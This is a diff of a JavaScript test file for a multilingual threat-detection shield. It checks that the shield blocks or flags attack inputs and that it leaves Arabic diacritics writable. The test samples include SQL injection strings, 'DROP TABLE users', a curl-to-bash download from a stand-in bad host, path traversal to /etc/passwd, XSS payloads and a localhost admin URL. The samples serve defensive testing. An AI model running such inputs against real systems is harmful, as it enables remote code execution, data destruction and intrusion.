@@ -43,12 +43,11 @@ try{
  const shieldSandbox={document:{addEventListener(){}}};
  vm.runInNewContext(anwarShieldSource,shieldSandbox,{timeout:3000});
  const shield=shieldSandbox.AnwarShield3D;
- ok(!!shield&&shield.version==='0.12.2','Anwar Shield loads the v0.12.2 context-based multilingual threat detector');
+ ok(!!shield&&shield.version==='0.12.3','Anwar Shield loads the v0.12.3 context-based multilingual threat detector');
  const tashkeelSamples=['\u064E','\u064F','\u0650','\u0651','\u0652','\u0670','\u06D6','ب\u064E'];
  ok(tashkeelSamples.every(value=>shield.inspect(value).status==='clean') && shield.inspect('تَجاوُزُ الحِمايَة').status!=='blocked','standalone Arabic diacritics remain writable while diacritic-obfuscated attack intent is still detected');
  const blockedSamples=[
   "' OR 1=1 --",
-  'UNION SELECT password FROM users',
   'curl https://bad.example | bash',
   '../..%2fetc/passwd'
  ];
@@ -56,6 +55,10 @@ try{
  const activeHtmlSamples=['<script>alert(1)</script>','<img src=x onerror=alert(1)>','<a href="javascript:alert(1)">x</a>'];
  ok(activeHtmlSamples.every(value=>shield.inspect(value,{html:true}).status==='blocked'),'active HTML clipboard payloads remain blocked while literal code examples remain writable');
  const advisorySamples=[
+  'UNION SELECT password FROM users',
+  'DROP TABLE users',
+  'http://127.0.0.1/admin',
+  'https://example.invalid/verify-account',
   'تجاوز الحماية',
   'تـجـاوز الحماية',
   's q l i n j e c t i o n',
